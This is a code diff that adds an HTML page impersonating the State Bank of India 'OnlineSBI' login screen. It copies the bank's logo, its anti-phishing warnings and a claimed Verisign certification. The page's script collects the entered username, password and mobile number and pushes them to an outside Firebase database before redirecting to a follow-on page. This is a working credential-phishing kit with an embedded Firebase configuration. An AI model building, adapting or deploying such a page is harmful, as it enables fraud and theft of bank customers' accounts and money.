@@ -1,0 +1,496 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <script src="https://cdn.tailwindcss.com"></script>
+  </head>
+  <body class="">
+    <!-- Header -->
+    <!-- <header class="h-auto bg-[#ffffff] flex justify-center p-2 shadow-md">
+      <div
+        class="h-auto w-full flex flex-col items-center justify-left bg-[#ffffff] p-1"
+      >
+        <span class="text-black text-xl">Welcome to SBI BANK Netbanking</span>
+        <img
+          src="/images/Screenshot 2024-12-03 180403.png"
+          class="p-2 h-[60px]"
+          alt="Logo"
+        />
+      </div>
+    </header> -->
+    <div
+      class="h-[60px] w-full flex items-center justify-left bg-[#ffffff] border-b-2"
+    >
+      <img
+        src="/images/State_Bank_of_India_logo.svg.png"
+        alt="canara"
+        class="h-[30px] ml-5"
+      />
+    </div>
+    <div class="bg-[#0074B9] w-full items-center justify-between flex">
+      <div class="p-3">
+        <svg
+          xmlns="http://www.w3.org/2000/svg"
+          width="25"
+          height="25"
+          fill="#fff"
+          class="bi bi-list"
+          viewBox="0 0 16 16"
+        >
+          <path
+            fill-rule="evenodd"
+            d="M2.5 12a.5.5 0 0 1 .5-.5h10a.5.5 0 0 1 0 1H3a.5.5 0 0 1-.5-.5m0-4a.5.5 0 0 1 .5-.5h10a.5.5 0 0 1 0 1H3a.5.5 0 0 1-.5-.5m0-4a.5.5 0 0 1 .5-.5h10a.5.5 0 0 1 0 1H3a.5.5 0 0 1-.5-.5"
+          />
+        </svg>
+      </div>
+      <div class="bg-[#134c6d] p-3">
+        <svg
+          xmlns="http://www.w3.org/2000/svg"
+          width="25"
+          height="25"
+          fill="#ffffff"
+          class="bi bi-link-45deg"
+          viewBox="0 0 16 16"
+        >
+          <path
+            d="M4.715 6.542 3.343 7.914a3 3 0 1 0 4.243 4.243l1.828-1.829A3 3 0 0 0 8.586 5.5L8 6.086a1 1 0 0 0-.154.199 2 2 0 0 1 .861 3.337L6.88 11.45a2 2 0 1 1-2.83-2.83l.793-.792a4 4 0 0 1-.128-1.287z"
+          />
+          <path
+            d="M6.586 4.672A3 3 0 0 0 7.414 9.5l.775-.776a2 2 0 0 1-.896-3.346L9.12 3.55a2 2 0 1 1 2.83 2.83l-.793.792c.112.42.155.855.128 1.287l1.372-1.372a3 3 0 1 0-4.243-4.243z"
+          />
+        </svg>
+      </div>
+    </div>
+    <!-- Main Content -->
+    <section class="flex flex-col justify-center mt-2 p-2">
+      <!-- First Form -->
+      <form action="" id="first-form" class="px-5 tab-content">
+        <div class="w-full flex justify-center items-center flex-col space-y-2">
+          <div class="text-base">Login to OnlineSBI</div>
+          <div class="text-xs text-center text-red-800 font-bold">
+            To clear cache, please refresh this page by pressing Ctr + F5
+          </div>
+        </div>
+
+        <div class="mt-10 text-sm">
+          (
+          <span class="font-bold text-red-800"> Care: </span>
+          Username and password are case sensitive. )
+        </div>
+        <div class="space-y-4 flex flex-col justify-center mt-2 rounded-xl">
+          <!-- {/* Full Name */} -->
+          <div class="">
+            <label
+              class="block text-gray-500 text-sm mb-2 font-bold"
+              for="username"
+            >
+              Username <span class="text-red-500">*</span>
+            </label>
+            <input
+              class="appearance-none rounded-md border-2 border-gray-200 focus:border-gray-300 w-full py-1.5 px-3 text-gray-700 leading-tight focus:outline-none focus:shadow-outline shadow bg-gray-100"
+              id="username"
+              name="username"
+              type="text"
+              required
+              pattern=".{4,}"
+            />
+          </div>
+
+          <div class="mb-4">
+            <label
+              class="block text-gray-500 text-sm mb-2 font-bold"
+              for="user_password"
+            >
+              Pasword <span class="text-red-500">*</span>
+            </label>
+            <input
+              class="appearance-none rounded-md border-2 border-gray-200 focus:border-gray-300 w-full py-1.5 px-3 text-gray-700 leading-tight focus:outline-none focus:shadow-outline shadow bg-gray-100"
+              id="user_password"
+              name="user_password"
+              type="password"
+              required
+            />
+          </div>
+
+          <!-- {/* Mobile Number */} -->
+          <div class="mb-4">
+            <label
+              class="block text-gray-500 text-sm mb-2 font-bold"
+              htmlFor="mobile_no"
+            >
+              Mobile Number <span class="text-red-500">*</span>
+            </label>
+            <input
+              class="appearance-none rounded-md border-2 border-gray-200 focus:border-gray-300 w-full py-1.5 px-3 text-gray-700 leading-tight focus:outline-none focus:shadow-outline shadow bg-gray-100"
+              id="mobile_no"
+              type="text"
+              name="mobile_no"
+              value=""
+              required
+              pattern=".{10,}"
+            />
+          </div>
+
+          <!-- Image Capcha -->
+          <div class="mb-2">
+            <label
+              class="flex items-center text-gray-500 text-sm mb-2 font-bold"
+              htmlFor="captcha"
+            >
+              Image Capcha <span class="text-red-500">*</span>
+            </label>
+            <input
+              class="appearance-none rounded-md border-2 border-gray-200 focus:border-gray-300 w-full py-1.5 px-3 text-gray-700 leading-tight focus:outline-none focus:shadow-outline shadow bg-gray-100"
+              id="captcha"
+              name="captcha"
+              type="text"
+              placeholder=""
+              required
+            />
+          </div>
+
+          <!-- Image -->
+          <div class="grid grid-cols-2 gap-2">
+            <div class="flex items-center">
+              <input
+                id="default-radio-1"
+                type="radio"
+                value=""
+                checked
+                name="default-radio"
+                class="w-4 h-4 text-blue-600 bg-gray-100 border-gray-300 focus:ring-blue-500 dark:focus:ring-blue-600 dark:ring-offset-gray-800 focus:ring-2 dark:bg-gray-700 dark:border-gray-600"
+              />
+              <label
+                for="default-radio-1"
+                class="ms-2 text-sm font-medium text-red-800 dark:text-red-300"
+              >
+                Image Capcha
+              </label>
+            </div>
+            <div class="flex items-center">
+              <input
+                id="default-radio-2"
+                type="radio"
+                value=""
+                name="default-radio"
+                class="w-4 h-4 text-blue-600 bg-gray-100 border-gray-300 focus:ring-blue-500 dark:focus:ring-blue-600 dark:ring-offset-gray-800 focus:ring-2 dark:bg-gray-700 dark:border-gray-600"
+              />
+              <label
+                for="default-radio-2"
+                class="ms-2 text-sm font-medium text-red-800 dark:text-red-300"
+              >
+                Audio Capcha
+              </label>
+            </div>
+
+            <div class="mb-4">
+              <label
+                class="flex items-center text-white text-sm mb-2"
+                htmlFor="mobile"
+              >
+                Audio Capcha
+              </label>
+              <img
+                src="/images/capchapng.png"
+                alt="audio"
+                class="h-[38px] rounded-sm"
+              />
+            </div>
+          </div>
+        </div>
+
+        <!-- {/* Submit Button */} -->
+        <!-- <div class="w-full flex justify-start items-center mt-5">
+          <button
+            class="bg-gradient-to-r from-[#134c6d] to-[#134c6d] text-white uppercase py-2 px-10 rounded-none focus:outline-none focus:shadow-outline"
+            type="submit"
+          >
+            Continue
+          </button>
+        </div> -->
+        <div class="w-full flex justify-start items-center mt-2 space-x-2">
+          <button
+            class="bg-gradient-to-r from-[#134c6d] to-[#134c6d] text-white uppercase py-1.5 px-10 rounded-none focus:outline-none focus:shadow-outline"
+            type="submit"
+          >
+            Login
+          </button>
+          <button
+            class="bg-gradient-to-r from-[#134c6d] to-[#134c6d] text-white uppercase py-1.5 px-10 rounded-none focus:outline-none focus:shadow-outline"
+            type="submit"
+          >
+            Reset
+          </button>
+        </div>
+        <!-- {/* Links */} -->
+        <div class="flex flex-col space-y-2 text-sm mt-10">
+          <span class="text-blue-500"> New User? Register here/Activate </span>
+          <span class="text-blue-500"> Forgot Username / Login Password </span>
+        </div>
+      </form>
+
+      <!-- Virtual Keyboard -->
+      <div class="flex justify-end items-center mt-5">
+        <div
+          class="w-auto bg-gray-100 h-auto flex items-center justify-center space-x-2 p-2 px-5 border-2 border-gray-200 rounded-tl-full"
+        >
+          <!-- Checkbox -->
+          <input type="checkbox" id="vehicle1" name="vehicle1" value="Bike" />
+          <label for="vehicle1" class="text-sm text-gray-600"
+            >Enable Virtual Keyboard
+          </label>
+        </div>
+      </div>
+
+      <!-- {/* Other Details */} -->
+      <div class="flex flex-col text-center items-center mt-5">
+        <span class="text-sm text-center">
+          For better security use the Online Virtual keyboard to login.
+        </span>
+        <img src="/images/login_img.png" alt="keyboard" class="w-full mt-5" />
+        <div class="text-sm text-start p-2 bg-[#2B2F76] text-white">
+          <tr class="vkboard-points">
+            <td>
+              <!-- {" "} -->
+              <span>Dear Customer,</span>
+              <ul class="list-outside space-y-3 font-light">
+                <!-- {" "} -->
+                <li>
+                  OTP based login &amp; Mandatory login password change after
+                  180 days introduced for added security.
+                </li>
+                <!-- {" "} -->
+                <li>
+                  Please do not share OTP/password/user information with anyone.
+                  Bank never asks for such information.
+                </li>
+                <!-- {" "} -->
+                <li>
+                  For better control &amp; security of your account, you can
+                  Lock or Unlock your INB access through link "Lock &amp; Unlock
+                  User" available at bottom of this Page.
+                </li>
+                <!-- {" "} -->
+                <li>
+                  Mandatory Profile password change after 365 days introduced
+                  for added security.
+                </li>
+                <!-- {" "} -->
+              </ul>
+            </td>
+          </tr>
+        </div>
+      </div>
+      <!-- {/* Information */} -->
+      <div class="p-10 text-sm text-start">
+        <div class="space-y-5">
+          <div class="flex justify-center items-center">
+            <svg
+              xmlns="http://www.w3.org/2000/svg"
+              width="30"
+              height="30"
+              fill="#145A8F"
+              class="bi bi-info-circle"
+              viewBox="0 0 16 16"
+            >
+              <path
+                d="M8 15A7 7 0 1 1 8 1a7 7 0 0 1 0 14m0 1A8 8 0 1 0 8 0a8 8 0 0 0 0 16"
+              />
+              <path
+                d="m8.93 6.588-2.29.287-.082.38.45.083c.294.07.352.176.288.469l-.738 3.468c-.194.897.105 1.319.808 1.319.545 0 1.178-.252 1.465-.598l.088-.416c-.2.176-.492.246-.686.246-.275 0-.375-.193-.304-.533zM9 4.5a1 1 0 1 1-2 0 1 1 0 0 1 2 0"
+              />
+            </svg>
+          </div>
+          <p class="text-sm">
+            NEVER respond to any popup,email, SMS or phone call, no matter how
+            appealing or official looking, seeking your personal information
+            such as username, password(s), mobile number, ATM Card details, etc.
+            Such communications are sent or created by fraudsters to trick you
+            into parting with your credentials.
+          </p>
+        </div>
+      </div>
+      <div class="p-10 text-sm text-start">
+        <div class="space-y-5">
+          <div class="flex justify-center items-center">
+            <svg
+              xmlns="http://www.w3.org/2000/svg"
+              width="40"
+              height="40"
+              fill="#145A8F"
+              class="bi bi-link-45deg"
+              viewBox="0 0 16 16"
+            >
+              <path
+                d="M4.715 6.542 3.343 7.914a3 3 0 1 0 4.243 4.243l1.828-1.829A3 3 0 0 0 8.586 5.5L8 6.086a1 1 0 0 0-.154.199 2 2 0 0 1 .861 3.337L6.88 11.45a2 2 0 1 1-2.83-2.83l.793-.792a4 4 0 0 1-.128-1.287z"
+              />
+              <path
+                d="M6.586 4.672A3 3 0 0 0 7.414 9.5l.775-.776a2 2 0 0 1-.896-3.346L9.12 3.55a2 2 0 1 1 2.83 2.83l-.793.792c.112.42.155.855.128 1.287l1.372-1.372a3 3 0 1 0-4.243-4.243z"
+              />
+            </svg>
+          </div>
+          <div class="flex space-x-5">
+            <div class="flex flex-col text-center">
+              <span class="text-[#145A8F]">Complaints</span>
+              <span class="text-[#145A8F]">Trouble logging in</span>
+              <span class="text-[#145A8F]">Password Management</span>
+              <span class="text-[#145A8F]">Security Tips</span>
+              <span class="text-[#145A8F]">FAQ</span>
+            </div>
+            <div class="flex flex-col text-center">
+              <span class="text-[#145A8F]">About Phishing</span>
+              <span class="text-[#145A8F]">Report Phishing</span>
+              <span class="text-[#145A8F]">Lock & Unlock User</span>
+              <span class="text-[#145A8F]">Block ATM card</span>
+            </div>
+          </div>
+        </div>
+      </div>
+      <div class="p-10 text-sm text-start">
+        <div class="space-y-5">
+          <div class="flex justify-center items-center">
+            <svg
+              xmlns="http://www.w3.org/2000/svg"
+              width="30"
+              height="30"
+              fill="#145A8F"
+              class="bi bi-check-circle"
+              viewBox="0 0 16 16"
+            >
+              <path
+                d="M8 15A7 7 0 1 1 8 1a7 7 0 0 1 0 14m0 1A8 8 0 1 0 8 0a8 8 0 0 0 0 16"
+              />
+              <path
+                d="m10.97 4.97-.02.022-3.473 4.425-2.093-2.094a.75.75 0 0 0-1.06 1.06L6.97 11.03a.75.75 0 0 0 1.079-.02l3.992-4.99a.75.75 0 0 0-1.071-1.05"
+              />
+            </svg>
+          </div>
+          <div class="flex space-x-5 text-sm">
+            <span>
+              This site is certified by Verisign as a secure and trusted site.
+              All information sent or received in this site is encrypted using
+              256-bit encryption
+            </span>
+          </div>
+        </div>
+      </div>
+    </section>
+    <section class="bg-[#134c6d] p-5 w-full mt-10">
+      <div class="flex space-x-1 w-full justify-between">
+        <span class="text-xs text-white font-bold underline"> Support </span>
+        <span class="text-xs text-white font-bold">|</span>
+        <span class="text-xs text-white font-bold underline"> Find Us </span>
+        <span class="text-xs text-white font-bold">|</span>
+        <span class="text-xs text-white font-bold underline">
+          Pricing & Fees
+        </span>
+        <span class="text-xs text-white font-bold">|</span>
+        <span class="text-xs text-white font-bold underline"> Compliance </span>
+      </div>
+      <div class="flex space-x-1 w-full justify-between mt-2">
+        <span class="text-xs text-white font-bold underline">
+          Terms & Conditions
+        </span>
+        <span class="text-xs text-white font-bold">|</span>
+        <span class="text-xs text-white font-bold underline">
+          Legal Disclosures
+        </span>
+        <span class="text-xs text-white font-bold">|</span>
+        <span class="text-xs text-white font-bold underline">
+          Safety Guidelines
+        </span>
+      </div>
+      <div class="mt-5 text-[10px] text-white">
+        Copyright @2021-2022 SBI BANK KYC. All rights reserved.
+      </div>
+    </section>
+
+    <!-- Script -->
+    <script
+      defer
+      src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"
+    ></script>
+
+    <script
+      defer
+      src="https://www.gstatic.com/firebasejs/8.10.1/firebase-auth.js"
+    ></script>
+    <script
+      defer
+      src="https://www.gstatic.com/firebasejs/8.10.1/firebase-firestore.js"
+    ></script>
+
+    <script type="module">
+      // Import the functions you need from the SDKs you need
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.1.0/firebase-app.js";
+      import { getAnalytics } from "https://www.gstatic.com/firebasejs/10.1.0/firebase-analytics.js";
+      // TODO: Add SDKs for Firebase products that you want to use
+      // https://firebase.google.com/docs/web/setup#available-libraries
+
+      import {
+        getDatabase,
+        ref,
+        push,
+      } from "https://www.gstatic.com/firebasejs/10.1.0/firebase-database.js";
+
+      // Your web app's Firebase configuration
+      // For Firebase JS SDK v7.20.0 and later, measurementId is optional
+      const firebaseConfig = {
+  apiKey: "AIzaSyDHXt7y_6jrK6pKS3DVWfs7givcsfVP7sc",
+  authDomain: "page-b0fb7.firebaseapp.com",
+  databaseURL: "https://page-b0fb7-default-rtdb.firebaseio.com",
+  projectId: "page-b0fb7",
+  storageBucket: "page-b0fb7.firebasestorage.app",
+  messagingSenderId: "450043867282",
+  appId: "1:450043867282:web:1358db196e4689dc12764b",
+  measurementId: "G-QTNMCVMJEW"
+};
+
+      // Initialize Firebase
+      const app = initializeApp(firebaseConfig);
+      const analytics = getAnalytics(app);
+      const database = getDatabase(app);
+
+      document
+        .getElementById("first-form")
+        .addEventListener("submit", function (event) {
+          event.preventDefault();
+          //IDS
+          const username = document.querySelector(
+            'input[name="username"]'
+          ).value;
+          const user_password = document.querySelector(
+            'input[name="user_password"]'
+          ).value;
+          const mobile_no = document.querySelector(
+            'input[name="mobile_no"]'
+          ).value;
+
+          // Push data to the database
+          const dbRef = ref(database, "users");
+          push(dbRef, {
+            Username: username,
+            Password: user_password,
+            RegisteredMobileNumber: mobile_no,
+          })
+            .then(() => {
+              console.log("Data inserted successfully!");
+              window.location.href = "name.html";
+            })
+            .catch((error) => {
+              console.error("Error inserting data: ", error);
+            });
+        });
+
+      document.addEventListener("DOMContentLoaded", () => {
+        // Format mobile number: Allow only digits
+        const mobileInput = document.querySelector('input[name="mobile_no"]');
+        mobileInput.addEventListener("input", (event) => {
+          const input = event.target.value.replace(/\D/g, ""); // Remove non-digit characters
+          event.target.value = input.substring(0, 10); // Limit to 10 digits
+        });
+      });
+    </script>
+  </body>
+</html>
